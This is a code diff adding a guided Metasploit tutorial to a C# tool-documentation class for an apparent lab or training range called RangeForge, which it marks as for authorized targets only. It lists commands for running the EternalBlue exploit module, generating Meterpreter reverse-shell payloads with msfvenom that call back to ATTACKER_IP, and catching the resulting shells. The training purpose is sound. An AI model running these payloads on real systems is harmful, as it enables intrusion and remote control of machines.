@@ -216,5 +216,63 @@ public static class GuidedToolDocs
                         C("interact", "interact AGENT_NAME"),
                     }),
             }),
+
+        new GuidedTool(
+            "metasploit", "Metasploit — exploitation framework",
+            "The de-facto exploitation framework: search and run exploit/auxiliary/post modules, set " +
+            "options, catch shells, generate payloads with msfvenom, and drive Meterpreter sessions. " +
+            "The interactive console runs right in this terminal. Authorized/lab targets only.",
+            "command -v msfconsole",
+            "Kali: preinstalled. Otherwise: sudo apt install -y metasploit-framework. Optional DB: msfdb init.",
+            new List<GuidedSection>
+            {
+                new("1. Start the console",
+                    "-q starts quietly. The optional Postgres DB records hosts/loot and speeds search.",
+                    new List<GuidedCommand> {
+                        C("Start msfconsole", "msfconsole -q"),
+                        C("Init + check the DB (once)", "msfdb init; msfconsole -q -x 'db_status'"),
+                    }),
+                new("2. Find and select a module",
+                    "Search by type/platform/keyword, select with use, then read its options. Modules are " +
+                    "exploit/, auxiliary/ (scanners, no shell), and post/ (after access).",
+                    new List<GuidedCommand> {
+                        C("Search", "search type:exploit platform:windows smb"),
+                        C("Use a module", "use exploit/windows/smb/ms17_010_eternalblue"),
+                        C("Show info + options", "info"),
+                        C("Show options", "show options"),
+                    }),
+                new("3. Configure and run",
+                    "Set the target (RHOSTS), your attack IP (LHOST) and a payload, then check/exploit. " +
+                    "Your LHOST is on RangeForge's header when a listener/payload is set.",
+                    new List<GuidedCommand> {
+                        C("Set target", "set RHOSTS 10.10.10.5"),
+                        C("Set your IP", "set LHOST ATTACKER_IP"),
+                        C("Set payload", "set payload windows/x64/meterpreter/reverse_tcp"),
+                        C("Verify (if supported)", "check"),
+                        C("Run", "exploit"),
+                    }),
+                new("4. Generate a payload (msfvenom)",
+                    "Standalone payloads to drop on a target. Run these at the shell (not inside msfconsole).",
+                    new List<GuidedCommand> {
+                        C("Windows exe", "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=ATTACKER_IP LPORT=4444 -f exe -o shell.exe"),
+                        C("Linux elf", "msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=ATTACKER_IP LPORT=4444 -f elf -o shell.elf"),
+                        C("List meterpreter payloads", "msfvenom -l payloads 2>/dev/null | grep meterpreter"),
+                    }),
+                new("5. Catch shells with a handler",
+                    "Start a listener that matches your payload before running it on the target. -j backgrounds it.",
+                    new List<GuidedCommand> {
+                        C("Use handler", "use exploit/multi/handler"),
+                        C("Match payload", "set payload windows/x64/meterpreter/reverse_tcp"),
+                        C("Set LHOST/LPORT + run", "set LHOST ATTACKER_IP; set LPORT 4444; run -j"),
+                    }),
+                new("6. Sessions and Meterpreter",
+                    "List and enter sessions; inside Meterpreter, enumerate and pivot. background returns to the console.",
+                    new List<GuidedCommand> {
+                        C("List sessions", "sessions -l"),
+                        C("Interact", "sessions -i 1"),
+                        C("Meterpreter: who/where am I", "getuid; sysinfo"),
+                        C("Meterpreter: drop to a shell", "shell"),
+                    }),
+            }),
     };
 }
